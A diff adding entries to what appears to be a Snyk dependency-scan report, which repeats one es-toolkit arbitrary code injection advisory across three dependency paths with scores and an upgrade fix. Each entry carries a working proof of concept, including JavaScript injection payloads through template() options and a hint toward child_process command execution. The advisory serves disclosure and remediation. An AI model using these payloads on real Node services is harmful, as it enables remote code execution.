+          "cvssVersion": "4.0",
+          "modificationTime": "2026-12-07T07:35:59.080947Z",
+          "severity": "medium",
+          "type": "primary",
+          "vector": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:L/VI:L/VA:L/SC:N/SI:N/SA:N/E:P"
+        },
+        {
+          "assigner": "Snyk",
+          "baseScore": 8.1,
+          "cvssVersion": "3.1",
+          "modificationTime": "2026-12-07T07:35:59.080947Z",
+          "severity": "high",
+          "type": "secondary",
+          "vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:H/E:P"
+        },
+        {
+          "assigner": "NVD",
+          "baseScore": 7.3,
+          "cvssVersion": "3.1",
+          "modificationTime": "2026-12-04T23:34:47.022120Z",
+          "severity": "high",
+          "type": "secondary",
+          "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:L/A:L"
+        },
+        {
+          "assigner": "Red Hat",
+          "baseScore": 7.3,
+          "cvssVersion": "3.1",
+          "modificationTime": "2026-12-07T07:30:57.306397Z",
+          "severity": "high",
+          "type": "secondary",
+          "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:L/A:L"
+        }
+      ],
+      "description": "## Overview\n[es-toolkit](https://www.npmjs.org/package/es-toolkit) is an A state-of-the-art, high-performance JavaScript utility library with a small bundle size and strong type annotations.\n\nAffected versions of this package are vulnerable to Arbitrary Code Injection via the `template` function in `src/compat/string/template.ts`, which assembles a JavaScript function body as a string and compiles it with `new Function`. Three option-derived values are spliced into that source without validation: `options.variable` is interpolated verbatim into the generated function's parameter list, keys of `options.imports` are passed directly as `new Function` parameter names, and `options.sourceURL` is placed in a `//# sourceURL=` line comment with only CR and LF stripped - leaving U+2028 and U+2029 able to terminate the comment and return the parser to source position. Because the constructed function is invoked immediately at compile time, injected code executes during the `template(...)` call itself, before the returned template function is ever called with data. In Node.js this yields full remote code execution with access to `require`, `process`, and the filesystem.\n\n**Note:** This is only exploitable when untrusted input reaches `options.variable`, a key of `options.imports`, or `options.sourceURL`, and only affects `es-toolkit/compat` - the modern root entry (`es-toolkit`) does not export `template`.\n## PoC\n```sh\nnpm install es-toolkit@1.51.0\n```\n\nEach snippet is independent; run in a fresh process.\n\n```js\n// Site 1 - options.variable\nconst { template } = require('es-toolkit/compat');\ntemplate('', { variable: '){ globalThis.PWNED = process.pid }; with(obj' })();\nconsole.log('executed:', globalThis.PWNED !== undefined, '| pid:', globalThis.PWNED);\n// es-toolkit 1.51.0: executed: true | pid: 47743\n```\n\n```js\n// Site 2 - keys of options.imports\nconst { template } = require('es-toolkit/compat');\ntemplate('', { imports: { 'x = (globalThis.PWNED = process.pid)': undefined } })();\nconsole.log('executed:', globalThis.PWNED !== undefined, '| pid:', globalThis.PWNED);\n// es-toolkit 1.51.0: executed: true | pid: 47744\n```\n\n```js\n// Site 3 - options.sourceURL, escaping the comment with U+2029\nconst { template } = require('es-toolkit/compat');\ntemplate('hi', { sourceURL: 'a.js\\u2029globalThis.PWNED = process.pid\\u2029//' })();\nconsole.log('executed:', globalThis.PWNED !== undefined, '| pid:', globalThis.PWNED);\n// es-toolkit 1.51.0: executed: true | pid: 47745\n```\n\nU+2028 works identically at site 3:\n\n```js\nconst { template } = require('es-toolkit/compat');\ntemplate('hi', { sourceURL: 'a.js\\u2028globalThis.PWNED_2028 = 1\\u2028//' })();\nconsole.log(globalThis.PWNED_2028); // 1\n```\n\nNegative control for site 3 — the two characters that *are* stripped:\n\n```js\nconst { template } = require('es-toolkit/compat');\ntemplate('hi', { sourceURL: 'a.js\\nglobalThis.PWNED_NL = 1\\n//' })();\nconsole.log(globalThis.PWNED_NL); // undefined  (\\n is replaced with a space)\n```\n\nSite 3's payloads use `\\u2028` / `\\u2029` escape sequences inside ordinary\nJavaScript string literals, so every snippet above is copy-pasteable as plain\nASCII.\n\nAll five snippets verified on 1.51.0. Note that sites 1 and 2 fire even though\nthe template string is empty and the compiled template is called with no data.\nReplacing any payload with `require('child_process').execSync('id')` gives\ncommand execution in a Node process.\n## Remediation\nUpgrade `es-toolkit` to version 1.53.1 or higher.\n## References\n- [GitHub Advisory](https://github.com/toss/es-toolkit/security/advisories/GHSA-mc5p-3gj7-h877)\n- [github.com](https://github.com/toss/es-toolkit/)\n- [GitHub Release](https://github.com/toss/es-toolkit/releases/tag/v1.53.1)\n- [NPM Security Placeholder](https://www.npmjs.com/package/es-toolkit/v/1.53.1)\n",
+      "disclosureTime": "2026-12-04T18:33:44.726000Z",
+      "epssDetails": {
+        "modelVersion": "v2026.06.15",
+        "percentile": "0.56690",
+        "probability": "0.00760"
+      },
+      "exploit": "Proof of Concept",
+      "exploitDetails": {
+        "maturityLevels": [
+          {
+            "format": "CVSSv3",
+            "level": "Proof of Concept",
+            "type": "secondary"
+          },
+          {
+            "format": "CVSSv4",
+            "level": "Proof of Concept",
+            "type": "primary"
+          }
+        ],
+        "sources": [
+          "Snyk"
+        ]
+      },
+      "fixedIn": [
+        "1.53.1"
+      ],
+      "from": [
+        "api@0.0.1",
+        "@nestjs/config@12.0.1",
+        "es-toolkit@1.52.0"
+      ],
+      "functions": [],
+      "functions_new": [],
+      "id": "SNYK-JS-ESTOOLKIT-23775762",
+      "identifiers": {
+        "CVE": [
+          "CVE-2026-144776"
+        ],
+        "CWE": [
+          "CWE-94"
+        ],
+        "GHSA": [
+          "GHSA-mc5p-3gj7-h877"
+        ]
+      },
+      "insights": {
+        "triageAdvice": null
+      },
+      "isDisputed": false,
+      "isPatchable": false,
+      "isUpgradable": true,
+      "language": "js",
+      "malicious": false,
+      "modificationTime": "2026-12-07T07:35:59.080947Z",
+      "moduleName": "es-toolkit",
+      "name": "es-toolkit",
+      "packageManager": "npm",
+      "packageName": "es-toolkit",
+      "patches": [],
+      "proprietary": false,
+      "publicationTime": "2026-12-05T15:01:12.032249Z",
+      "references": [
+        {
+          "title": "GitHub Advisory",
+          "url": "https://github.com/toss/es-toolkit/security/advisories/GHSA-mc5p-3gj7-h877"
+        },
+        {
+          "title": "github.com",
+          "url": "https://github.com/toss/es-toolkit/"
+        },
+        {
+          "title": "GitHub Release",
+          "url": "https://github.com/toss/es-toolkit/releases/tag/v1.53.1"
+        },
+        {
+          "title": "NPM Security Placeholder",
+          "url": "https://www.npmjs.com/package/es-toolkit/v/1.53.1"
+        }
+      ],
+      "semver": {
+        "vulnerable": [
+          ">=1.26.0 <1.53.1"
+        ]
+      },
+      "severity": "medium",
+      "severityBasedOn": "CVSS",
+      "severityWithCritical": "medium",
+      "socialTrendAlert": false,
+      "title": "Arbitrary Code Injection",
+      "upgradePath": [
+        false,
+        "@nestjs/config@12.1.1",
+        "es-toolkit@1.53.1"
+      ],
+      "version": "1.52.0"
+    },
+    {
+      "CVSSv3": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:H/E:P",
+      "alternativeIds": [],
+      "creationTime": "2026-12-05T15:01:11.889462Z",
+      "credit": [
+        "brad"
+      ],
+      "cvssDetails": [
+        {
+          "assigner": "NVD",
+          "cvssV3BaseScore": 7.3,
+          "cvssV3Vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:L/A:L",
+          "modificationTime": "2026-12-04T23:34:47.022120Z",
+          "severity": "high"
+        },
+        {
+          "assigner": "Red Hat",
+          "cvssV3BaseScore": 7.3,
+          "cvssV3Vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:L/A:L",
+          "modificationTime": "2026-12-07T07:30:57.306397Z",
+          "severity": "high"
+        }
+      ],
+      "cvssScore": 6.9,
+      "cvssSources": [
+        {
+          "assigner": "Snyk",
+          "baseScore": 6.9,
+          "cvssVersion": "4.0",
+          "modificationTime": "2026-12-07T07:35:59.080947Z",
+          "severity": "medium",
+          "type": "primary",
+          "vector": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:L/VI:L/VA:L/SC:N/SI:N/SA:N/E:P"
+        },
+        {
+          "assigner": "Snyk",
+          "baseScore": 8.1,
+          "cvssVersion": "3.1",
+          "modificationTime": "2026-12-07T07:35:59.080947Z",
+          "severity": "high",
+          "type": "secondary",
+          "vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:H/E:P"
+        },
+        {
+          "assigner": "NVD",
+          "baseScore": 7.3,
+          "cvssVersion": "3.1",
+          "modificationTime": "2026-12-04T23:34:47.022120Z",
+          "severity": "high",
+          "type": "secondary",
+          "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:L/A:L"
+        },
+        {
+          "assigner": "Red Hat",
+          "baseScore": 7.3,
+          "cvssVersion": "3.1",
+          "modificationTime": "2026-12-07T07:30:57.306397Z",
+          "severity": "high",
+          "type": "secondary",
+          "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:L/A:L"
+        }
+      ],
+      "description": "## Overview\n[es-toolkit](https://www.npmjs.org/package/es-toolkit) is an A state-of-the-art, high-performance JavaScript utility library with a small bundle size and strong type annotations.\n\nAffected versions of this package are vulnerable to Arbitrary Code Injection via the `template` function in `src/compat/string/template.ts`, which assembles a JavaScript function body as a string and compiles it with `new Function`. Three option-derived values are spliced into that source without validation: `options.variable` is interpolated verbatim into the generated function's parameter list, keys of `options.imports` are passed directly as `new Function` parameter names, and `options.sourceURL` is placed in a `//# sourceURL=` line comment with only CR and LF stripped - leaving U+2028 and U+2029 able to terminate the comment and return the parser to source position. Because the constructed function is invoked immediately at compile time, injected code executes during the `template(...)` call itself, before the returned template function is ever called with data. In Node.js this yields full remote code execution with access to `require`, `process`, and the filesystem.\n\n**Note:** This is only exploitable when untrusted input reaches `options.variable`, a key of `options.imports`, or `options.sourceURL`, and only affects `es-toolkit/compat` - the modern root entry (`es-toolkit`) does not export `template`.\n## PoC\n```sh\nnpm install es-toolkit@1.51.0\n```\n\nEach snippet is independent; run in a fresh process.\n\n```js\n// Site 1 - options.variable\nconst { template } = require('es-toolkit/compat');\ntemplate('', { variable: '){ globalThis.PWNED = process.pid }; with(obj' })();\nconsole.log('executed:', globalThis.PWNED !== undefined, '| pid:', globalThis.PWNED);\n// es-toolkit 1.51.0: executed: true | pid: 47743\n```\n\n```js\n// Site 2 - keys of options.imports\nconst { template } = require('es-toolkit/compat');\ntemplate('', { imports: { 'x = (globalThis.PWNED = process.pid)': undefined } })();\nconsole.log('executed:', globalThis.PWNED !== undefined, '| pid:', globalThis.PWNED);\n// es-toolkit 1.51.0: executed: true | pid: 47744\n```\n\n```js\n// Site 3 - options.sourceURL, escaping the comment with U+2029\nconst { template } = require('es-toolkit/compat');\ntemplate('hi', { sourceURL: 'a.js\\u2029globalThis.PWNED = process.pid\\u2029//' })();\nconsole.log('executed:', globalThis.PWNED !== undefined, '| pid:', globalThis.PWNED);\n// es-toolkit 1.51.0: executed: true | pid: 47745\n```\n\nU+2028 works identically at site 3:\n\n```js\nconst { template } = require('es-toolkit/compat');\ntemplate('hi', { sourceURL: 'a.js\\u2028globalThis.PWNED_2028 = 1\\u2028//' })();\nconsole.log(globalThis.PWNED_2028); // 1\n```\n\nNegative control for site 3 — the two characters that *are* stripped:\n\n```js\nconst { template } = require('es-toolkit/compat');\ntemplate('hi', { sourceURL: 'a.js\\nglobalThis.PWNED_NL = 1\\n//' })();\nconsole.log(globalThis.PWNED_NL); // undefined  (\\n is replaced with a space)\n```\n\nSite 3's payloads use `\\u2028` / `\\u2029` escape sequences inside ordinary\nJavaScript string literals, so every snippet above is copy-pasteable as plain\nASCII.\n\nAll five snippets verified on 1.51.0. Note that sites 1 and 2 fire even though\nthe template string is empty and the compiled template is called with no data.\nReplacing any payload with `require('child_process').execSync('id')` gives\ncommand execution in a Node process.\n## Remediation\nUpgrade `es-toolkit` to version 1.53.1 or higher.\n## References\n- [GitHub Advisory](https://github.com/toss/es-toolkit/security/advisories/GHSA-mc5p-3gj7-h877)\n- [github.com](https://github.com/toss/es-toolkit/)\n- [GitHub Release](https://github.com/toss/es-toolkit/releases/tag/v1.53.1)\n- [NPM Security Placeholder](https://www.npmjs.com/package/es-toolkit/v/1.53.1)\n",
+      "disclosureTime": "2026-12-04T18:33:44.726000Z",
+      "epssDetails": {
+        "modelVersion": "v2026.06.15",
+        "percentile": "0.56690",
+        "probability": "0.00760"
+      },
+      "exploit": "Proof of Concept",
+      "exploitDetails": {
+        "maturityLevels": [
+          {
+            "format": "CVSSv3",
+            "level": "Proof of Concept",
+            "type": "secondary"
+          },
+          {
+            "format": "CVSSv4",
+            "level": "Proof of Concept",
+            "type": "primary"
+          }
+        ],
+        "sources": [
+          "Snyk"
+        ]
+      },
+      "fixedIn": [
+        "1.53.1"
+      ],
+      "from": [
+        "api@0.0.1",
+        "@nestjs/swagger@12.0.2",
+        "es-toolkit@1.52.0"
+      ],
+      "functions": [],
+      "functions_new": [],
+      "id": "SNYK-JS-ESTOOLKIT-23775762",
+      "identifiers": {
+        "CVE": [
+          "CVE-2026-144776"
+        ],
+        "CWE": [
+          "CWE-94"
+        ],
+        "GHSA": [
+          "GHSA-mc5p-3gj7-h877"
+        ]
+      },
+      "insights": {
+        "triageAdvice": null
+      },
+      "isDisputed": false,
+      "isPatchable": false,
+      "isUpgradable": true,
+      "language": "js",
+      "malicious": false,
+      "modificationTime": "2026-12-07T07:35:59.080947Z",
+      "moduleName": "es-toolkit",
+      "name": "es-toolkit",
+      "packageManager": "npm",
+      "packageName": "es-toolkit",
+      "patches": [],
+      "proprietary": false,
+      "publicationTime": "2026-12-05T15:01:12.032249Z",
+      "references": [
+        {
+          "title": "GitHub Advisory",
+          "url": "https://github.com/toss/es-toolkit/security/advisories/GHSA-mc5p-3gj7-h877"
+        },
+        {
+          "title": "github.com",
+          "url": "https://github.com/toss/es-toolkit/"
+        },
+        {
+          "title": "GitHub Release",
+          "url": "https://github.com/toss/es-toolkit/releases/tag/v1.53.1"
+        },
+        {
+          "title": "NPM Security Placeholder",
+          "url": "https://www.npmjs.com/package/es-toolkit/v/1.53.1"
+        }
+      ],
+      "semver": {
+        "vulnerable": [
+          ">=1.26.0 <1.53.1"
+        ]
+      },
+      "severity": "medium",
+      "severityBasedOn": "CVSS",
+      "severityWithCritical": "medium",
+      "socialTrendAlert": false,
+      "title": "Arbitrary Code Injection",
+      "upgradePath": [
+        false,
+        "@nestjs/swagger@12.1.1",
+        "es-toolkit@1.53.1"
+      ],
+      "version": "1.52.0"
+    },
+    {
+      "CVSSv3": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:H/E:P",
+      "alternativeIds": [],
+      "creationTime": "2026-12-05T15:01:11.889462Z",
+      "credit": [
+        "brad"
+      ],
+      "cvssDetails": [
+        {
+          "assigner": "NVD",
+          "cvssV3BaseScore": 7.3,
+          "cvssV3Vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:L/A:L",
+          "modificationTime": "2026-12-04T23:34:47.022120Z",
+          "severity": "high"
+        },
+        {
+          "assigner": "Red Hat",
+          "cvssV3BaseScore": 7.3,
+          "cvssV3Vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:L/A:L",
+          "modificationTime": "2026-12-07T07:30:57.306397Z",
+          "severity": "high"
+        }
+      ],
+      "cvssScore": 6.9,
+      "cvssSources": [
+        {
+          "assigner": "Snyk",
+          "baseScore": 6.9,
+          "cvssVersion": "4.0",
+          "modificationTime": "2026-12-07T07:35:59.080947Z",
+          "severity": "medium",
+          "type": "primary",
+          "vector": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:L/VI:L/VA:L/SC:N/SI:N/SA:N/E:P"
+        },
+        {
+          "assigner": "Snyk",
+          "baseScore": 8.1,
+          "cvssVersion": "3.1",
+          "modificationTime": "2026-12-07T07:35:59.080947Z",
+          "severity": "high",
+          "type": "secondary",
+          "vector": "CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:H/A:H/E:P"
+        },
+        {
+          "assigner": "NVD",
+          "baseScore": 7.3,
+          "cvssVersion": "3.1",
+          "modificationTime": "2026-12-04T23:34:47.022120Z",
+          "severity": "high",
+          "type": "secondary",
+          "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:L/A:L"
+        },
+        {
+          "assigner": "Red Hat",
+          "baseScore": 7.3,
+          "cvssVersion": "3.1",
+          "modificationTime": "2026-12-07T07:30:57.306397Z",
+          "severity": "high",
+          "type": "secondary",
+          "vector": "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:L/I:L/A:L"
+        }
+      ],
+      "description": "## Overview\n[es-toolkit](https://www.npmjs.org/package/es-toolkit) is an A state-of-the-art, high-performance JavaScript utility library with a small bundle size and strong type annotations.\n\nAffected versions of this package are vulnerable to Arbitrary Code Injection via the `template` function in `src/compat/string/template.ts`, which assembles a JavaScript function body as a string and compiles it with `new Function`. Three option-derived values are spliced into that source without validation: `options.variable` is interpolated verbatim into the generated function's parameter list, keys of `options.imports` are passed directly as `new Function` parameter names, and `options.sourceURL` is placed in a `//# sourceURL=` line comment with only CR and LF stripped - leaving U+2028 and U+2029 able to terminate the comment and return the parser to source position. Because the constructed function is invoked immediately at compile time, injected code executes during the `template(...)` call itself, before the returned template function is ever called with data. In Node.js this yields full remote code execution with access to `require`, `process`, and the filesystem.\n\n**Note:** This is only exploitable when untrusted input reaches `options.variable`, a key of `options.imports`, or `options.sourceURL`, and only affects `es-toolkit/compat` - the modern root entry (`es-toolkit`) does not export `template`.\n## PoC\n```sh\nnpm install es-toolkit@1.51.0\n```\n\nEach snippet is independent; run in a fresh process.\n\n```js\n// Site 1 - options.variable\nconst { template } = require('es-toolkit/compat');\ntemplate('', { variable: '){ globalThis.PWNED = process.pid }; with(obj' })();\nconsole.log('executed:', globalThis.PWNED !== undefined, '| pid:', globalThis.PWNED);\n// es-toolkit 1.51.0: executed: true | pid: 47743\n```\n\n```js\n// Site 2 - keys of options.imports\nconst { template } = require('es-toolkit/compat');\ntemplate('', { imports: { 'x = (globalThis.PWNED = process.pid)': undefined } })();\nconsole.log('executed:', globalThis.PWNED !== undefined, '| pid:', globalThis.PWNED);\n// es-toolkit 1.51.0: executed: true | pid: 47744\n```\n\n```js\n// Site 3 - options.sourceURL, escaping the comment with U+2029\nconst { template } = require('es-toolkit/compat');\ntemplate('hi', { sourceURL: 'a.js\\u2029globalThis.PWNED = process.pid\\u2029//' })();\nconsole.log('executed:', globalThis.PWNED !== undefined, '| pid:', globalThis.PWNED);\n// es-toolkit 1.51.0: executed: true | pid: 47745\n```\n\nU+2028 works identically at site 3:\n\n```js\nconst { template } = require('es-toolkit/compat');\ntemplate('hi', { sourceURL: 'a.js\\u2028globalThis.PWNED_2028 = 1\\u2028//' })();\nconsole.log(globalThis.PWNED_2028); // 1\n```\n\nNegative control for site 3 — the two characters that *are* stripped:\n\n```js\nconst { template } = require('es-toolkit/compat');\ntemplate('hi', { sourceURL: 'a.js\\nglobalThis.PWNED_NL = 1\\n//' })();\nconsole.log(globalThis.PWNED_NL); // undefined  (\\n is replaced with a space)\n```\n\nSite 3's payloads use `\\u2028` / `\\u2029` escape sequences inside ordinary\nJavaScript string literals, so every snippet above is copy-pasteable as plain\nASCII.\n\nAll five snippets verified on 1.51.0. Note that sites 1 and 2 fire even though\nthe template string is empty and the compiled template is called with no data.\nReplacing any payload with `require('child_process').execSync('id')` gives\ncommand execution in a Node process.\n## Remediation\nUpgrade `es-toolkit` to version 1.53.1 or higher.\n## References\n- [GitHub Advisory](https://github.com/toss/es-toolkit/security/advisories/GHSA-mc5p-3gj7-h877)\n- [github.com](https://github.com/toss/es-toolkit/)\n- [GitHub Release](https://github.com/toss/es-toolkit/releases/tag/v1.53.1)\n- [NPM Security Placeholder](https://www.npmjs.com/package/es-toolkit/v/1.53.1)\n",
+      "disclosureTime": "2026-12-04T18:33:44.726000Z",
+      "epssDetails": {
+        "modelVersion": "v2026.06.15",
+        "percentile": "0.56690",
+        "probability": "0.00760"
+      },
+      "exploit": "Proof of Concept",
+      "exploitDetails": {
+        "maturityLevels": [
+          {
+            "format": "CVSSv3",
+            "level": "Proof of Concept",
+            "type": "secondary"
+          },
+          {
+            "format": "CVSSv4",
+            "level": "Proof of Concept",
+            "type": "primary"
+          }
+        ],
+        "sources": [
+          "Snyk"
+        ]
+      },
+      "fixedIn": [
+        "1.53.1"
+      ],
+      "from": [
+        "api@0.0.1",
+        "nestjs-zod@5.5.0",
+        "@nestjs/swagger@12.0.2",
+        "es-toolkit@1.52.0"
+      ],
+      "functions": [],
+      "functions_new": [],
+      "id": "SNYK-JS-ESTOOLKIT-23775762",
+      "identifiers": {
+        "CVE": [
+          "CVE-2026-144776"
+        ],
+        "CWE": [
+          "CWE-94"
+        ],
+        "GHSA": [
+          "GHSA-mc5p-3gj7-h877"
+        ]
+      },
+      "insights": {
+        "triageAdvice": null
+      },
+      "isDisputed": false,
+      "isPatchable": false,
+      "isUpgradable": false,
+      "language": "js",
+      "malicious": false,
+      "modificationTime": "2026-12-07T07:35:59.080947Z",
+      "moduleName": "es-toolkit",
+      "name": "es-toolkit",
+      "packageManager": "npm",
+      "packageName": "es-toolkit",
+      "patches": [],
+      "proprietary": false,
+      "publicationTime": "2026-12-05T15:01:12.032249Z",
+      "references": [
+        {
+          "title": "GitHub Advisory",
+          "url": "https://github.com/toss/es-toolkit/security/advisories/GHSA-mc5p-3gj7-h877"
+        },
+        {
+          "title": "github.com",
+          "url": "https://github.com/toss/es-toolkit/"
+        },
+        {
+          "title": "GitHub Release",
+          "url": "https://github.com/toss/es-toolkit/releases/tag/v1.53.1"
+        },
+        {
+          "title": "NPM Security Placeholder",
+          "url": "https://www.npmjs.com/package/es-toolkit/v/1.53.1"
+        }
+      ],
+      "semver": {
+        "vulnerable": [
+          ">=1.26.0 <1.53.1"
+        ]
+      },
+      "severity": "medium",
+      "severityBasedOn": "CVSS",
+      "severityWithCritical": "medium",
+      "socialTrendAlert": false,
+      "title": "Arbitrary Code Injection",
+      "upgradePath": [],
+      "version": "1.52.0"
+    }
+  ]
+}
